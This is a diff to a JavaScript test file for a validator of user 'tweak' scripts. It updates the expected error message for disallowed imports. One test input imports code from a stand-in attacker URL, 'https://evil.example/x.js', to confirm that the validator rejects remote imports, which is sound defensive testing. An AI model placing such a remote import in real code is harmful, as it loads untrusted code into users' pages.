@@ -124,7 +124,7 @@ test("v2: capability-scoped runtime names, ask() literal, imports, full access",
   expect(messages(`ask("Is it spam?", "x", "boolean");`, caps("ai"))).toEqual([]);
   expect(messages(`const q = "Is it spam?"; ask(q, "x", "boolean");`, caps("ai"))).toContain("ask()'s instruction must be a string literal; pass page data as the second argument");
   expect(messages(`import { a } from "./lib/a.js"; import { ago } from "riff:dates"; log(a, ago);`, caps())).toEqual([]);
-  expect(messages(`import x from "https://evil.example/x.js"; log(x);`, caps())).toContain('import from "./lib/<name>.js" or "riff:<lib>", not "https://evil.example/x.js"');
+  expect(messages(`import x from "https://evil.example/x.js"; log(x);`, caps())).toContain('import from "./lib/<name>.js", "riff:<lib>" or "pkg:<package>", not "https://evil.example/x.js"');
   expect(messages(`document.title = "x";`, caps("full-access"))).toEqual([]);
   expect(checkTweakCode(`document.title;`, caps()).at(0)?.suggestion).toContain("full access");
 });
